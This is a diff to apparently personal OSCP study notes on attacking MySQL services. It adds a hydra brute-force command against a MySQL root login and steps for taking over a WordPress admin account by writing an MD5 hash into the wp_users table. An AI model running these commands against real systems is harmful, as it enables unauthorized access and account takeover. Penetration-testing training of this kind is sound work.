@@ -104,8 +104,15 @@ https://github.com/WDavid404/OSCP/issues/5#issuecomment-2036961705
 mysql -u root -h 192.168.171.74 -p --skip-ssl (try common credential root:root)
 mysql -u root -h 192.168.193.11 --port 3306 --skip-ssl
 
-
+//Bruteforce password attack for root user
 hydra -l root -P /urs/share/wordlists/rockyou.txt mysql://192.168.226.118
+
+//update admin‘s password on mysql 
+[kali] To generate md5 hash for password '12345'
+echo -n '12345' |md5sum; echo " "
+--> 827ccb0eea8a706c4c34a16891f84e7b
+then,
+[target] UPDATE wp_users SET user_pass="827ccb0eea8a706c4c34a16891f84e7b" where id=1;
 ```
 
 
